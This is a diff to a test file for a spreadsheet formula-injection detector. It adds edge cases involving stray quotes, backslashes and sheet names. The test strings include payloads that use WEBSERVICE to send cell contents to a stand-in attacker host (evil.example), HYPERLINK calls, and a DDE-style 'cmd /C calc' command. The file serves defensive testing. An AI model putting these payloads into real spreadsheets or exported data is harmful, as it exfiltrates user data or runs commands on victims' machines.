@@ -78,6 +78,14 @@ class TestFormulaInjection:
             '| +0&"\\|"&WEBSERVICE("http://evil.example/?d="&A1) |',
             '+0&"|"&WEBSERVICE("http://evil.example/?d="&A1)',
             '+1 + HYPERLINK("http://evil.example")',
+            # A stray quote in an earlier cell must not shift the pairing.
+            "| 5\" screen | -cmd|' /C calc & rem \"'!A0 |",
+            '| 5" screen | +0&"|"&WEBSERVICE("http://evil.example") |',
+            # Excel strings have no backslash escape.
+            '+0&"C:\\"&"|"&WEBSERVICE("http://evil.example")',
+            # A quote inside a sheet name is not a string quote.
+            '-1-\'a"b\'!A1&"|"&WEBSERVICE("http://evil.example")',
+            "-1-'a\"b'!A1+cmd|' \"'!A0",
             # A space before the bracket of a function that reaches outside.
             '+HYPERLINK ("http://evil.example","x")',
             '| -webservice  ("http://evil.example") |',
@@ -102,6 +110,7 @@ class TestFormulaInjection:
             "| @bob (lead) | +1-555-0100 |",
             "| -5ms(avg) | +3% |",
             "| -5ms| wow! |",
+            '| 5" screen | -5ms | 7" see parse(1) |',
             "| -status | Warning! |",
             "| -foo | a != b |",
             "@alice please check parse_args() before merging",
